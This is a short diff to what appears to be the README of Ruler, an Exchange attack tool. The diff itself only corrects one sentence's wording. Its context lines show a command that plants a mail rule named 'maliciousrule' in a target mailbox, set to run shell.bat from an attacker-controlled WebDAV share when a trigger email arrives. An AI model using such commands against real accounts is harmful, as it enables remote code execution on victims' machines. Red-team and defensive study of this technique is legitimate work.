@@ -71,7 +71,7 @@ go run webdavserv.go -d /path/to/directory/to/serve
 ```
 
 ## Create a Rule
-To create the new rule user Ruler and:
+To create the new rule with Ruler:
 
 ```
 ./ruler --email user@targetdomain.com --username username add --location "\\\\yourserver\\webdav\\shell.bat" --trigger "popashell" --name maliciousrule
